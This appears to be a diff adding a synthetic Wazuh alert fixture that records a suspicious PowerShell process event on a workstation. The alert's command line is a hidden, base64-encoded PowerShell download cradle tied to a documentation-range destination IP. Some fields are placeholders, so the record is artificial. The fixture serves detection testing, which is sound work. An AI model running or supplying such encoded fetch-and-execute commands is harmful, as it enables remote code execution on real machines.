@@ -1,0 +1,52 @@
+{
+  "timestamp": "2026-10-28T10:28:00.000+0000",
+  "rule": {
+    "level": 12,
+    "description": "Suspicious PowerShell: encoded command with download cradle",
+    "id": "92027",
+    "groups": [
+      "sysmon_event1",
+      "process"
+    ],
+    "firedtimes": 1,
+    "mitre": {
+      "id": [
+        "T1059.001"
+      ],
+      "tactic": [
+        "tactic"
+      ],
+      "technique": [
+        "technique"
+      ]
+    }
+  },
+  "agent": {
+    "id": "003",
+    "name": "acme-ws-014",
+    "ip": "10.22.0.12"
+  },
+  "manager": {
+    "name": "wazuh-acme"
+  },
+  "id": "1793183280.acme-00050",
+  "decoder": {
+    "name": "sysmon_event1"
+  },
+  "location": "journald",
+  "data": {
+    "win": {
+      "system": {
+        "eventID": "1"
+      },
+      "eventdata": {
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "parentImage": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "commandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+        "targetUserName": "bob.smith",
+        "destinationIp": "198.51.100.23",
+        "hashes": "SHA256=9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08"
+      }
+    }
+  }
+}
